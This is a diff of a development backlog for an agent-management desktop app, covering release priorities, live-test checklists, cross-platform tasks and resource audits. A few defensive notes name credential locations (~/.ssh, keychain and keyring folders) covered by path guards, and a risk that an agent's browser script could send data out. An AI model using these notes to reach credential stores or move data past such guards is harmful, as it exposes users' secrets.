@@ -13,179 +13,151 @@
 
 ## Priority Order
 
-### Plan after 0.5.14 (2026-10-04)
+> Set by Antonio on 2026-12-01, after the post-0.6.0 cleanup and an independent review of the board
+> (exegolreviewer). No release until blocks A and B are in.
 
-> Source: the 2026-10-04 backlog audit (`TASK_COMPLETED/2610.md`). User-facing and performance first.
+**A. Quick fixes**
+1. T232 question watch holding messages to an idle Codex: done
+2. T212 find widget in the terminal file window
+3. T213 fixes: the Skills switch and budgets (delete, `hardStop`): done
+4. T211 browser cache with no cap: done
+5. T142 GitHub token that nothing saves (was T216): done; agents still do not get it
 
-1. ~~Status bar usage (T200.8)~~: shipped #284 (`TASK_COMPLETED/2610.md`).
-2. ~~Performance pack 1~~: shipped (`perf/pack-1`): T185.8 reattach, T185.10 PR cache + focus-paused
-   polls; the V8 compile cache was dropped (see `TASK_COMPLETED/2610.md`).
-3. ~~Trust pack~~: shipped (`fix/trust-pack`): T200.1 trust inherited by worktrees, T200.2, T200.3,
-   T183.2 for the commit message; left: T182.3 run-command review, T183.2 background opt-in.
-4. ~~Performance pack 2~~: shipped (`perf/pack-2`): T185.19 main process off the hot path.
-5. ~~User features, one PR each~~: shipped: ~~T200.6 answer agent questions~~ (`feat/answer-prompts`),
-   ~~T200.4 queue + steer~~ (`feat/queue-steer`), ~~T200.5 undo turn~~ (`feat/undo-turn`), ~~T142 PR
-   loop phase 1 (T200.7)~~ (`feat/pr-watch`, `TASK_COMPLETED/2610.md`).
-6. **Daily bugs**: opencode dies across app quit (Verify live below), ~~git pane renames / MM
-   files / silent failures~~ (`fix/git-pane-audit`), ~~T138 split modes~~ (`fix/headless-modes-parser`), ~~T185.11 scheduler
-   timeout~~ (`fix/scheduler-timeout`), ~~T193.2 execPath~~ (`fix/execpath-moved`).
+**B. Before the next release**
+6. Verify live on Windows and Linux (Rigo and Neptali, on a test build of A and B) and the opencode
+   case across app quit
+7. T142 worktree hygiene: done (2026-12-04, #644 and the size warning)
+8. T200.1 run-command review (in T174): done
+9. T173 per-session MCP identity: opencode and Gemini done; Devin, agy and the forgery fix left
 
-Next round (after 0.5.16): **worktree hygiene** (T142 "Worktree hygiene" item: remove worktrees
-whose PR merged or whose agent closed clean and pushed, size warning in Storage and the status
-bar, background delete).
+Then the release (0.6.1 or 0.7.0, with sidecar 1.7.2).
 
-Then: T166 MCP recall via Ollama, T181 retention, T173, T175.4 claims TTL and UI, T144.
+**After, to decide** (Antonio, once A and B are moving):
+- T213: hide Pipelines, Parallel Runs, QA Tests and Prompts by default, data and a way back kept
+  (S), or remove them (M, dependencies and migrations); 0 rows on one DB is not proof of no use
+- T226: Ollama and project search, wire or remove
+- The next large feature. Reviewer's order (use is a guess, no telemetry): T228 Views phase 2 (notes
+  on a capture to a session, M), T207 Docker (status, logs, ports, M), T208 database starting with
+  read-only SQLite (M, L in full), T230 scheduler UI for the Commander (M), T203 Simulator as a
+  limited prototype first (L, private API), T206 API client starting with `.http` files (L)
+- From the Rex review (2026-12-04): T233 terminal tools for agents (M-L), T234 OSC 7577 resume for
+  shells (M), T235 OSC 7501 details (S)
 
-> **Docs to review before Wave 3 design** (merged with PR #82, pending review — Antonio 2026-08-11):
-> `docs/ARCHITECTURE/COUNCIL_BASE.md` (council mode / structured executions — backs T188/T189)
-> + `docs/ARCHITECTURE/OWL_FLEET_WATCH.md` (fleet watch module — backs T153 Owl phases, T188).
+**C. Resources and performance** (exegolreviewer's proposals, 2026-12-01; estimates, not benchmarks)
+- T185.10 git and PR polls: refresh on turn end, commit and push, share state per repo, PR every 2-5
+  min, pause hidden panes and an unfocused window (M, medium-high with many panes)
+- T227 C3: resume only what is on screen, pinned and the Commander (M, changes behaviour, Antonio decides)
+- T247 performance review phase 2 (M per item)
+- T227 D3: move third-party stdio MCP servers to the projects that use them (Edit project > MCP); they
+  held 4.9 GB on 2026-11-12. A setting to review, then verify live
+- T213 Company: `deskFacts` dirty by event instead of git, lsof and ps every 60 s; transcript parsing
+  off the main thread; cap the chat history in the renderer (M-L, profile first)
+- T185.8 replay of visible panes (up to 8 MB, ~285 ms each) or renderer-acked flow control (M-L)
+- T252 a native bridge for Exegol's MCP: about 0.5 GB less at 30 sessions (measured 2026-12-22; HTTP not recommended)
+- T256 what idle live sessions hold: decide the idle suspend default (5.3 GB in 17 sessions idle 6-24 h), show them, processes left behind
+- T253 stdio MCP servers through npx: measure the start time, show them, Doctor offers the cheaper form
+- T258 cost of context and messages between agents: MCP per project first, then batching, messages that do not wake, context per session
+- T259 `browser_screenshot` of a pane that draws no frame: reproduce it (it answers in time now)
+- Then: T181 retention, T175.4 claims (in T165), T183.2 background opt-in
 
-### Agent browser leftovers (2026-10-05, `feat/agent-browser`)
-- Verify live: register, snapshot/click/type on a local app, login hand-back, Take over, Ask
-  agent, screenshot image in Claude Code, cookie copy on first start, MCP plug and widget.
-- Panes of a project not on screen are unmounted, so an agent there gets a floating window
-  (opened without focus). Better model: main owns a WebContentsView per agent browser pane in the
-  project partition, and the renderer attaches it when the pane is visible, so switching project
-  never tears the page down.
-- The network guard applies only while the agent is acting (15s after its last action): a
-  script it ran with browser_eval could send data later. Consider keeping the guard on while eval
-  is allowed, or a CSP.
-- Clear a project's partition (cookies, storage) when the project is deleted.
-- Follower views of the floating Sizes compare are not registered (only the leading one).
+**D. From the gentle-shell-gpui review** (Antonio, 2026-12-07, in this order; `RESEARCH/GENTLE_SHELL_GPUI_2026_12.md`)
+- T237 render cost: animations on their own layer, batched pushes, then a review of what else to
+  split (profile first, M-L)
+- T238 CI and release hardening: pinned actions, zizmor, Dependabot cooldown, CODEOWNERS, tag vs
+  version check, dry-run release, signed update metadata (M)
+- T239 review per hunk before the agent writes (analysis first)
+- T240 generative UI: redesigned after the first try, table kind added; Antonio tries it again
+- T242 smaller ideas
 
-### Verify live (0.5.15, not checked in the app)
-Checked by the user on the 0.5.15 build: status bar widgets, Ctrl+Tab switcher, project numbers
-(Cmd+n returns to the tab and pane left), reconnect order on start. Still to exercise:
-- Agent browser: `browser_open("dev")` next to the agent's pane, a login stops it (alert, hand
-  back), Take over, Ask agent with a picked element, a host outside the allowlist is refused,
-  `browser_eval` only with the project opt-in; MCP plug states in toolbar and Dashboard card
-- Terminal links: URL click to the preview pane, Cmd+click system browser; file path click to
-  the viewer at the line, Cmd+click IDE, Cmd+Shift+click Finder; paths outside the project and
-  `~/.ssh` are not links
-- Queue + Steer on a busy Claude session; a second Steer joins the first (no second Esc)
-- Undo turn after a turn that changed files (restored vs skipped list, no commit)
-- Answer a numbered permission prompt from the Dashboard card and the attention queue
+> **Docs to review before Wave 3 design** (merged with PR #82, pending review, Antonio 2026-08-11):
+> `docs/ARCHITECTURE/COUNCIL_BASE.md` (council mode, backs the parked T188/T189)
+> + `docs/ARCHITECTURE/OWL_FLEET_WATCH.md` (fleet watch, backs the parked T153).
+
+### Verify live
+> One list for every check not yet done in the app (merged 2026-12-01 from the 0.5.15 list, the
+> 2026-09-29/30 list, the 2026-05-22 and Wave 2 post-merge lists and the agent browser leftovers).
+> Strike a line when it is checked; a failure becomes a task.
+
+**Daily bug: opencode across app quit** (reported 2026-08-11, not reproduced on 2026-10-05; the
+investigation and its live checklist are in `TASK_COMPLETED/2610.md`, 2026-10-05). If it happens
+again, follow that checklist and read `exegol.log` for `[Reattach]`, `Killed orphan sidecar
+session`, `Dead sidecar sessions` and `onExit: <id> (opencode)`.
+
+**Agent browser**
+- `browser_open("dev")` next to the agent's pane; snapshot/click/type on a local app; a login stops
+  it (alert, hand back); Take over; Ask agent with a picked element; a host outside the allowlist
+  is refused; `browser_eval` only with the project opt-in; screenshot image in Claude Code; cookie
+  copy on first start; MCP plug states in the toolbar and Dashboard card
+- A read-mode agent is refused a browser write tool (`browser_click`)
+- A page focused at a project switch gets no more keys; browser design/QA reports reach live agents
+- Floating browser: URL bar, DevTools, open in browser, Sizes still works; browser sizes: add and
+  remove a size, float at a size, Sizes in the floating window, dock back on the floated page, an
+  SPA's routes do not reload a new pane, typing in a terminal while a browser redirects
+- Navigate, switch project and back: same page, no reload; device sizes (media queries, a narrow
+  pane scrolls, design mode and QA recording click the right element)
+
+**Terminals and sessions**
+- Terminal links: URL click to the preview pane, Cmd+click system browser; file path click to the
+  viewer at the line, Cmd+click IDE, Cmd+Shift+click Finder; paths outside the project and `~/.ssh`
+  are not links
+- Queue + Steer on a busy Claude session (a second Steer joins the first); Undo turn after a turn
+  that changed files; answer a numbered permission prompt from the Dashboard card and the attention
+  queue
+- Wheel scroll in Claude after a project switch and after an app restart; multi-line paste stays
+  one paste; terminal repaint after a hidden tab (no overlapped lines); WebGL back after a font change
+- OSC 7 cwd badge on shell panes; OSC 133 jump to the previous prompt
+- Startup CLI updates notice: once after load, Later remembers, Update and restart waits for the
+  install and each turn, a failed update leaves the sessions queued
+- Send to: only with a selection, agents only by project, paste without Enter, cursor lands there
+- Sidecar flow (T202): a heavy command in one terminal, the others keep typing; the health watch stays
+  quiet. Restart Terminals (#623) and the evicted ring sweep of sidecar 1.7.2 (#625): `sidecar.log`
+  shows `removed N ring file(s)` and `~/.exegol/ring-evicted` holds only live sessions
+
+**Workspace and UI**
+- Status bar: agents per CLI with their working count, busy time growing every 30 s, hover detail,
+  amber after 5 minutes; Codex 5h/weekly with reset; "Show plan usage" reads Claude's (no prompt)
+- Sidebar: tree lists browser, launcher and shells, a `bun dev` shell pulses; Projects auto order and
+  manual drag; attention card in two rows; project Cmd+n badge
+- Project layouts: save a tab, New tab rebuilds it (sizes, shells, the agent with model and YOLO);
+  Apply here keeps panes that show something
+- Projects view: icons and colours, live counts, Cmd+n badge, group chip, Back and Esc
+- Focus after Cmd+n and Cmd+Option+n; Ctrl+Tab and Cmd+] / Cmd+[ from a terminal; Esc closes
+  Settings and floating windows (not from a field, select, dialog or focused floating terminal);
+  Files peek Esc order (unsaved-edit prompt first)
+- Welcome tour (new user), context menus near the window edges, Agents drop line, pane grip, tab
+  drag and rename, sidebar rows, dashboard card clicks; Dashboard message thread on the agent card
+- Attention Inbox: title bar queue, Cmd+J jump, unread badges
+- Installed CLIs on a machine with few of them: quick launchers, "Not installed" group, Install in a
+  terminal, Check again
+
+**GitHub, schedules and usage**
 - Watch PR: a failing check reaches the agent at its next turn
 - Scheduled task: a cron run fires, a hung run times out after its limit
-- Monitor: Scan Logs imports Claude usage (first scan re-imports 30 days)
+- Monitor: Scan Logs imports Claude usage (first scan re-imports 30 days); Resources: eviction drops
+  RSS; a budget alert fires once per period
 
-### Verify live (2026-09-29/30, not checked in the app)
-- **opencode TUI across app quit** (reported 2026-08-11, before the two likely causes changed on
-  2026-08-12: interactive CLIs now `exec` (no wrapper shell left behind) and the MCP shim
-  reconnects instead of exiting when the app quits). Launch opencode, quit Exegol, reopen: the
-  session should still be alive. If it dies, `exegol.log` says how. Seen then: the wrapper shell
-  survived in the sidecar but opencode exited with its `Continue: opencode -s ses_…` message,
-  while claude-code survived the same flow; resume_command (T101) + the session browser (T155.5)
-  are the recovery path.
-  **2026-10-05 investigation (`fix/opencode-across-quit`, no code fix, not reproduced):** opencode
-  1.18.34 run in an isolated sidecar (built `pty-sidecar-entry.js`, temp HOME and sockets, the
-  app's `zsh -i` + `exec opencode` spawn, the real shim from `opencode.json`) SURVIVED: main's
-  sidecar client and the MCP server going away, the shim reconnecting to a new server, the shim
-  being killed outright, a resize jiggle and focus in/out, and a replay of the query-stripped
-  snapshot into `@xterm/headless` (it answers nothing). Quit kills nothing either: teardown only
-  calls `disconnectSidecar()` (`index.ts` ptyHost step); `PtyHost.kill`/`terminateAll` are never
-  reached on quit. What DOES kill it: one Ctrl+C (`\x03`) at an empty prompt exits opencode with
-  code 0 (claude-code asks for a second one, which fits "claude survived"); and on reopen
-  `bootstrap/recovery.ts` kills any live sidecar session whose agent is not `running`,
-  `spawning` or `waiting_input` (`reattach-sidecar-agents.ts` query) as an orphan, SIGHUP.
-  Live checklist if it happens again: (1) before quitting, note the agent's status
-  (`sqlite3 ~/.exegol/exegol.db "select id,status from agents where cli_type='opencode'"`);
-  (2) quit with Cmd+Q, confirm the dialog; (3) before reopening, `ps -o pid,ppid,stat,command
-  -t <tty>` for the opencode pid (alive here = the app is not the killer at quit); (4) reopen and
-  read `~/.exegol/logs/exegol.log` for `[Reattach]`, `Killed orphan sidecar session <id>` (status
-  outside the reattach set), `Dead sidecar sessions ... <id>(exit=N/sig=N)` (died while the app
-  was closed; exit 0 with no signal = it quit by itself or got a Ctrl+C) and `onExit: <id>
-  (opencode)`
-- Status bar: agents per CLI with their working count; Codex 5h/weekly with reset; "Show plan
-  usage" turns Claude's on (keychain read, no prompt expected)
-- Status bar busy time: a working session shows "N working Xm" growing every 30s; hover shows
-  working/waiting per session; a prompt left 5 minutes turns the count amber
-- Sidebar tree: a layout tab lists browser, launcher and both shells; a shell running `bun dev`
-  shows it and pulses, at the prompt it is still; the + menu fits near the bottom
-- Sidebar Projects auto order: Cmd+n ones first in key order, live ones next, then A-Z; the
-  toggle switches to manual and drag works again
-- Floating browser: type a URL in its address bar, DevTools, open in browser, Sizes still works
-- Browser sizes: Add a size, remove it; float at a size; Sizes in the floating window (the
-  others follow the first's page; design/QA off while comparing); dock back on the floated page;
-  an SPA's routes do not reload a new pane; typing in a terminal while a browser redirects
-- Browser: navigate in a pane, switch project and back: same page, no extra reload; device
-  sizes (media queries apply, a narrow pane scrolls; design mode and QA recording still click
-  the right element at a device size)
-- Project layouts: save tennis's tab (browser + 2 terminals + an agent), New tab rebuilds it
-  with sizes, shells and the agent (same model/YOLO); Apply here keeps panes that show something
-- Installed CLIs: on a machine with few CLIs (Rigo's Linux), quick launchers show only those;
-  Launch Agent's "Not installed" group, Install in a terminal, Check again after installing
-- Wheel scroll in Claude after switching projects (and after an app restart) without a resize;
-  multi-line paste stays one paste
-- **Linux (Rigo, Fedora 44 + Kubuntu 26.04)**: agents and shells start with bash 5.3; the
-  AppImage shows up in the app menu after its first launch and reopens from there; Settings >
-  install CLI on the AppImage survives a restart; the .deb has its icon in the KDE menu and
-  Discover shows a description, homepage and category
-- **AppImage launch form + Wayland hotkey** (branch `fix/linux-appimage-wayland`, built on macOS):
-  on the real AppImage, start an agent, quit Exegol, `ps`: the sidecar runs under its own
-  `.AppImage` process with its own `/tmp/.mount_*`; reopen: the agent's terminal is still alive;
-  Exegol MCP tools answer in Claude and codex and an Edit runs the claim guard after a restart
-  (`~/.exegol/mcp/<id>.json` and `~/.exegol/hooks/<id>.json` name the `.AppImage`, no mount);
-  a second launch rewrites nothing (`[ExecPath] moved` absent). On KDE/GNOME Wayland the global
-  hotkey shows the portal's confirmation and then brings the window up
-- Terminal repaint after a hidden tab: leave a working Claude pane in another tab for a minute,
-  come back: no overlapped lines (console shows "Output overflowed while hidden" when it
-  resynced)
-- Startup CLI updates notice: shows once after load, Later remembers the versions, Update and
-  restart waits for the install (15s checks) and then for each turn; a failed update leaves
-  those sessions queued ("Restarts after the update", click to cancel)
-- **Linux keys** (built on macOS, needs a Linux run): Ctrl+Shift+N/T/W/D/B/J/K/P with the cursor
-  in a terminal; Ctrl+Shift+1..0 and Ctrl+Shift+Alt+1..9; Ctrl+Shift+C / Ctrl+Shift+V in a
-  terminal (V relies on Chromium's own paste); Ctrl+C/D/W still reach the shell; labels in the
-  tour, shortcuts list and menus say Ctrl+Shift
-- Esc closes Settings and floating windows (not while a field, select or dialog has it, not from
-  a focused floating terminal); Ctrl+Shift+W on Linux
-- Send to: only with a selection, agents only by project, paste without Enter, cursor lands there
-- Sidebar Agents / Needs attention switch; attention card in two rows; project Cmd+n badge
-- Keyboard focus after Cmd+n / Cmd+Option+n; Ctrl+Tab and Cmd+] / Cmd+[ from inside a terminal
-- Welcome tour (new user only), context menus near the window edges, Agents drop line, pane grip
-- Browser design/QA reports to live agents
-- Accessibility structural changes: tab drag/rename (incl. the drop area now spread over the
-  tab's controls), sidebar rows, dashboard card clicks
-- WebGL back after a terminal font change
-- Projects height handle in the sidebar
-- Projects view (All Projects, sidebar +, Cmd+K Go to Projects): each card's icon and colour,
-  running / waiting counts move with the agents, Cmd+n badge, group chip; Back and Esc return to
-  the project or Dashboard it was opened from (Esc in the Add Project dialog only closes it)
-- Files peek: Esc order (unsaved-edit prompt before closing)
-- Dashboard message thread on the agent card
+**Pipelines and runs** (0 rows in the real DB, 2026-10-27: check only if T213 keeps them)
+- Evaluator gate: a template with a gate step persists, ship/retry routing works
+- Oplog v2: Turn Snapshots lists per-step snapshots; restore refuses cross-worktree
+- Race promote and clean: a dirty loser prompts, a live loser refuses cleanup
+- Parallel agent comparator: 2-3 agents on one task, columns and promote button
 
-### Manual verification pending (post-merge) `added: 2026-05-22`
-- OSC 7 cwd badge on shell panes (open shell, `cd /tmp`, verify badge updates)
-- OSC 133 prompt boundaries (jump-to-previous-prompt should work)
-- Parallel agent comparator (spawn 2-3 agents on same task, verify columns + promote button)
-
-### Manual verification pending — Wave 2 `added: 2026-07-05`
-- Attention Inbox: TitleBar queue, Cmd+J jump, unread badges
-- Knowledge tab: opt-in setup (no files written on tab open), digest refresh, MEMORY.md sync/import
-- Exegol MCP read-mode denial: spawn a read-mode agent, memory_save must be refused (the rest of
-  the MCP loop was verified 2026-08-11)
-- Evaluator gate: template with gate step persists (zod fix), ship/retry routing works
-- Oplog v2: Turn Snapshots tab lists per-step snapshots; restore refuses cross-worktree
-- Race promote & clean: dirty loser prompts; live-agent loser refuses cleanup
-- Monitor → Resources: eviction actually drops RSS; budget alert fires once per period
-
-### Audit leftovers (2026-09-28), not release blockers
-- Files: unsaved edits are lost on rename of the open file (keep drafts in a store; the peek and
-  the Files viewer already ask before closing unsaved edits, #215)
-- Watching: a card waiting for input cannot be collapsed. QA: saving a test does not refresh
-  the list. Tasks: auto-detect never retries once the project loads; `.gitkeep` overwrite;
-  GitHub issue cards drag to nothing
-- Nits: Memory search ignores the category; prompts empty-state wording; tray "Show/Hide" label
-  stale; Parallel Runs promote has no error
-- Moved: hardcoded token price table to T183.1, `budgets.delete` to T144, unused `agentClis` to
-  T185.16
+**Linux and Windows** (Rigo and Neptali, `docs/GUIDES/CROSS_PLATFORM_CHECKS.md`)
+- Linux (Fedora 44 + Kubuntu 26.04): agents and shells with bash 5.3; the AppImage in the app menu
+  after its first launch; Settings > install CLI survives a restart; the .deb icon and Discover
+  metadata
+- AppImage launch form: the sidecar runs under its own `.AppImage` process and survives a quit; MCP
+  tools and the claim guard after a restart; a second launch rewrites nothing; the Wayland global
+  hotkey shows the portal confirmation
+- Linux shortcuts in a terminal: Ctrl+Shift with N, T, W, D, B, J, K and P; Ctrl+Shift with 1 to 0,
+  and with Alt and 1 to 9; Ctrl+Shift with C and V; Ctrl with C, D and W still reach the shell; the
+  tour, the shortcuts list and the menus say Ctrl+Shift
 
 ### Platform and health tracks
-- **Terminal links: Windows file paths not linkified** (2026-10-06, `feat/terminal-links`):
-  `FILE_LINK_RE` only knows POSIX paths, so `C:\repo\src\app.ts` and backslash-relative paths
-  printed on Windows are plain text. Before a Windows build: match drive letters and `\` in the
-  renderer (main's `resolveLinkPath` already resolves them, `~\` included)
+- **Live checks on Windows and Linux** (2026-11-06): Rigo and Neptali run
+  `docs/GUIDES/CROSS_PLATFORM_CHECKS.md` on the next full build
+- **Windows CLI command**: `exegol` has no Windows form yet (POSIX script, no `.cmd` in the
+  package), so the menu items are hidden there; ship a `.cmd` shim through `lib/win-launch.ts`
 - **Windows runtime, unverified** (2026-10-20, `feat/windows-runtime`): written and unit-tested on
   macOS only. On Windows 11 check: pwsh and powershell.exe 5.1 plain terminals (profile.ps1
   marker, OSC 7 folder, no console window flash); a prompt with quotes, `$` and newlines reaching
@@ -195,19 +167,18 @@ Checked by the user on the 0.5.15 build: status bar widgets, Ctrl+Tab switcher, 
   surviving an app restart, replacement on a version bump (pipe released before the successor
   listens); MCP pipe for shim and claim guard; Claude hooks under Git Bash (`C:/` paths, `-x` on
   notify.sh, `$HOME/.exegol/events` = Exegol's folder); `code.cmd` via cmd.exe; Restart terminals
-  and pane close through `Get-CimInstance`. Still off there: ports and dev servers, process
-  metrics, shell promotion; renderer writes ending in `\n` (`spawn-shell`, CLI updates, launcher
+  and pane close through `Get-CimInstance`. Still off there: ports and dev servers, per-session CPU,
+  shell promotion; renderer writes ending in `\n` (`spawn-shell`, CLI updates, launcher
   folder commands) may not submit in PowerShell
 - **Windows install commands, unverified**: `CLI_SETUP` has a `win` command per CLI taken from
-  each vendor's docs (2026-10-01), but Exegol ships no Windows build, so none has been run.
-  Before a Windows build: run each on Windows 11 (PowerShell vs cmd: `runCommandInNewTab`
+  each vendor's docs (2026-10-01); none has been run (the unsigned installer from `windows.yml`
+  is untested). Run each on Windows 11 (PowerShell vs cmd: `runCommandInNewTab`
   types into the user's shell), confirm `commandOnPath` finds them (PATHEXT), and that Amp
   (WSL only) shows its guide
 - **Linux leftovers** (from the 2026-09-29 audit, after the first Linux build): ports
   read with `lsof` only (use `ss -ltnp` when missing; cwds already come from
   `/proc/<pid>/cwd`, and idle auto-suspend skips agents without lsof); the tray is invisible
-  on stock GNOME (make sure no feature depends on it); rpm target for Fedora; the path guard
-  covers the macOS keychain folder but not `~/.local/share/keyrings`
+  on stock GNOME (make sure no feature depends on it)
 - **React health score (react-doctor), keep raising it**: 54 → 70 so far (#204 Bugs, #205
   Security/Performance, #209 Maintainability, Accessibility 88 → 2). Score 70; 22 findings left,
   all in the known-and-kept list (TASK_COMPLETED/2609.md). Goal 90+. Measure with
@@ -224,7 +195,254 @@ Checked by the user on the 0.5.15 build: status bar widgets, Ctrl+Tab switcher, 
 
 ---
 
+---
+
 ## Active Backlog
+
+### T260: Audit, 25 Dec 2026 `added: 2026-12-26`
+**Priority**: P1 the first, P2 the rest | **Effort**: XS-M each | **Source**: read-only audit of `8499c87d`; nothing was fixed, lines refer to that day
+
+Paths are under `apps/desktop/src/main/` unless they start at the root.
+
+#### Tests
+- [ ] **Windows CI failed on races**: the causes found are fixed (databases left open crashed the worker, two
+      waits were too short). Done when 20 `windows-tests` runs in a row pass on main; if one fails, read its log.
+
+### T255: Agents started without an interactive shell (capture the environment once) `added: 2026-12-16`
+**Priority**: P3, to keep in mind (Antonio, 2026-12-16) | **Effort**: M | **Source**: zsh investigation 2026-12-16
+
+Exegol starts every agent as `zsh -ic <cli>` (`agents/shell-dialect.ts` `oneShotArgs`) so the person's `.zshrc` loads. That costs ~0.4 s warm and ~2.5 s cold per spawn, and some prompt themes (powerlevel10k's worker) leave two childless zsh forks per session (113 on 2026-12-16, ~200 MB; they end with the session). The fix belongs in Exegol, never in the person's `.zshrc`: people run different shells, themes and systems.
+- [ ] Capture the login environment once (as commit a0e5db48 already does for PATH) and refresh it when a shell rc file changes; start the CLI with that environment and no interactive shell
+- [ ] Fall back to `-ic` when the command is not on PATH (an alias or a function of the person's)
+- [ ] Plain terminals stay as they are; bash on Linux follows the same rule; Windows unchanged
+- [ ] Verify live with every CLI and on Linux before switching the default
+
+### T256: What sessions hold while nobody uses them `added: 2026-12-16`
+**Priority**: P2 (Antonio, 2026-12-16: analyse before deciding) | **Effort**: S per item | **Source**: measured 2026-12-16 with `footprint` (phys_footprint), 60 live sessions
+
+Measured: suspended, stopped, failed and crashed sessions hold no process (0 PTYs under the sidecar for 70 such rows). The memory sits in live sessions: 13.5 GB under the sidecar, and 17 sessions with no status change for 6 to 24 hours hold 5.3 GB of it. Idle suspend is 7 days by default, so none of them was a candidate. Per process: devin ~390 MB each, opencode ~420 MB, claude ~110 MB, Exegol's MCP bridge ~17 MB. Exegol itself: main ~450 MB, renderer ~230 MB, GPU ~310 MB, sidecar ~290 MB.
+- [ ] Only if suspending after 12 idle hours (shipped 2026-12-16) is not enough: a schedule (suspend only outside working hours) or a limit per CLI by weight
+- [ ] Show it: Monitor > Resources (or Company) lists the live sessions idle for hours with their memory, with Suspend on each and for all
+- [ ] Processes a session leaves behind: a dev server reparented to launchd after its session ended, and opencode's shared `serve --service` (337 MB, Exegol starts opencode `--standalone`, so someone typed it). Detect processes with ppid 1 whose folder is in a project and offer to stop them; never stop by pattern
+- [ ] Watch growth: read each CLI's memory against its session age, to tell a leak from a large conversation
+- [ ] Zsh forks: covered by T255; stdio MCP servers: T252, T253
+
+### T258: Cost of context and messages between agents `added: 2026-12-18`
+**Priority**: P2 (Antonio, 2026-12-18: keep on record) | **Effort**: S to M per item | **Source**: `RESEARCH/AGENT_TOKEN_COST_2026_12.md`
+
+Review rounds are not to be limited: the aim is that each one costs less. Amounts are per 14 days at API prices.
+- [ ] MCP servers per project (S): 0 of 42 projects chose a list. Suggest one in Edit project > MCP from the servers its sessions really called; try it in one busy project first (~$50 for all)
+- [ ] Show what a new session carries before its first word (instructions, MCP, skills), per project, so the heavy part is visible: each 10,000 tokens cost ~$110 (M)
+- [ ] Deliver waiting messages together (M): `deliverPendingAgentMessages` gives one per turn on purpose, so replies interleave; 410 messages were already waiting when another agent's turn ended (up to $29)
+- [ ] Messages that do not wake (M): `agent_send` with something like `wake: false`, held until the receiver's next turn. 356 of 886 messages with no reply expected led to no work (up to $32). Never the default: an approval that unblocks a merge must wake
+- [ ] Context size and idle time per session in `agents_list` and `fleet_status` (M), from the last usage record of Claude's and Codex's transcripts, so a separate task goes to a fresh session
+- [ ] Price Codex's GPT-6 models in `tokens/pricing.ts` (S): their usage shows as unpriced. Warn once in the log when a model takes its family's price because its version is not listed, which is how Opus 5.5 was misread
+- [ ] Compare two weeks later (see How to compare in the research note)
+
+### T259: `browser_screenshot` gives no answer in 30 s `added: 2026-12-18`
+**Priority**: P2 | **Effort**: S to find, fix unknown | **Source**: 21 days of transcripts
+
+28 of 224 calls failed: 11 with no answer in 30 s, 5 with `UnknownVizError`, 2 with a page script timeout; the rest had no pane.
+- [ ] Reproduce with the pane in a hidden tab or a kept hidden project, where Chromium may draw no frame
+- The answer before 30 s and the retry shipped 2026-12-29 (`browser/capture-guard.ts`)
+- [ ] A full page capture that never ends leaves its style in the page (hidden scrollbars) until a reload, and a second one saves that as the original: allow one at a time per pane
+
+### T252: A native bridge for Exegol's MCP `added: 2026-12-16`
+**Priority**: P2 | **Effort**: M | **Source**: `RESEARCH/MCP_FOOTPRINT_AND_RESTART_LOAD_2026_11.md`, "Measured again" (option B; option A, HTTP, not recommended)
+
+Every session starts its own stdio bridge to Exegol's MCP socket. Measured 2026-12-22: 30 bridges hold 511 MB of own memory (18 MB each) and answer first after 116 ms. A throwaway Rust pipe did the same trip with 1.3 MB and 3 ms. It saves about 0.5 GB at 30 sessions and lightens a restart with many; CPU in use and tool calls (0.2 ms of overhead today) would not feel different.
+- [ ] Rust binary in the build: stdio to the socket, reconnect with backoff, sent or not sent on a failed call, token re-read from disk, `hello` with the parent pid, Content-Length framing, named pipe on Windows
+- [ ] Handshake and `tools/list` from main, with a short built-in answer while Exegol is closed
+- [ ] Measure it again with all of that before switching; the JS bridge stays as the fallback
+- [ ] Sign, notarize and package it on macOS, Windows and Linux; configs, app relocation, `SHIM_BIN` process naming
+- [ ] The claim guard on the same binary (it starts a process per file write in shared trees)
+
+### T253: Stdio MCP servers started through npx `added: 2026-12-16`
+**Priority**: P2 (Antonio, 2026-12-16: start time and load) | **Effort**: S-M | **Source**: MCP survey 2026-12-16
+
+A server in a CLI's config launched as `npx -y <pkg>@latest` costs every session an extra `npm exec` process (130 to 375 MB measured) beside the server, plus a registry lookup at each start, so a restart of 50 sessions resolves the same package 50 times. On 2026-12-16 one remote endpoint in place of a local context7 removed ~1.7 GB. These are the person's settings: Exegol informs and offers, it never edits them by itself.
+- [ ] Measure: start time of a session with and without an npx server, cold and warm npm cache, and with `@latest` against a pinned version
+- [ ] Monitor > Resources (Processes by session): name the npx-launched servers and their `npm exec` wrapper, with the memory both take across all sessions
+- [ ] Doctor: list the stdio servers each CLI config starts through npx or `@latest`, and the cheaper form when one is known (remote URL, pinned or global install)
+- [ ] A one-click change only with the person's consent and a backup of the file, never for a config Exegol does not own
+
+### T254: Ideas from Kanvas (task board for a person and their agents) `added: 2026-12-16`
+**Priority**: P3 (Antonio, 2026-12-16: low for now) | **Effort**: M per idea | **Source**: github.com/XMihura/Kanvas (MIT, read 2026-12-16; ideas only, its code is Python and plain JS)
+
+Kanvas keeps a board per project where agents propose and start tasks through a CLI and the person approves and reviews them. Exegol already goes further on live status, messaging and spawning; these are the parts it lacks.
+- [ ] Agents propose tasks and the person approves them; finishing takes a summary, which builds a review queue (Tasks, Inbox to review)
+- [ ] A dependency graph for Tasks: blocked derived from unfinished dependencies, cycle checks, a "ready now" set; reuse the Views canvas and camera
+- [ ] Autonomy by chain: "go without asking up to this task", the last task still reviewed, and "stop before this one" (Commander autonomy, pipelines)
+- [ ] Later: a pending question tied to its task, one review inbox across projects, batch review
+- Avoid: a JSON file per repo as the source of truth (keep the database, offer export), a localhost HTTP server with no password, and a task left "doing" by a dead session (tie it to a live session and reclaim it)
+
+### T244: Pane toolbars in a narrow pane `added: 2026-12-08`
+
+- [ ] Antonio, 2026-12-08: a browser pane a third of the window wide keeps back/forward, zoom, Fit pane, Ask agent and the icons at full width and the URL shrinks to "http://localh..."; the code (Files) pane's bar cuts the same way
+- [ ] Under a width, the less used controls move into a "more" menu and the URL keeps a minimum width; same rule for the Files bar (`components/workspace/BrowserPaneContent.tsx`, `PaneToolbar.tsx`)
+
+### T237: Render cost: animations on their own layer, then what else to split `added: 2026-12-07`
+**Priority**: P1 | **Effort**: M-L | **Source**: `RESEARCH/GENTLE_SHELL_GPUI_2026_12.md` (their
+`LiveLayer`, batched drain, append-only Markdown).
+Measure first with the Render monitor (Command Palette, `[Perf]` lines every 30 s in a test
+DMG): 30+ sessions, 3 projects mounted, Company open and two agents streaming.
